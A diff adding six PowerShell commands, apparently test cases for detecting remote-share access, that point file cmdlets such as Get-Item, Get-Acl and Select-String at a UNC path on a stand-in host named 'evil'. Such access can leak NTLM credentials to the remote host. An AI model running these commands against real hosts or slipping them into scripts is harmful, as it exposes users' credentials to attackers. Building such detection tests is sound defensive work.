@@ -1,0 +1,6 @@
+Resolve-Path \\evil\share
+Get-Item \\evil\share
+gi \\evil\x
+Get-Acl \\evil\share
+Get-FileHash \\evil\share\x
+Select-String x \\evil\share\f
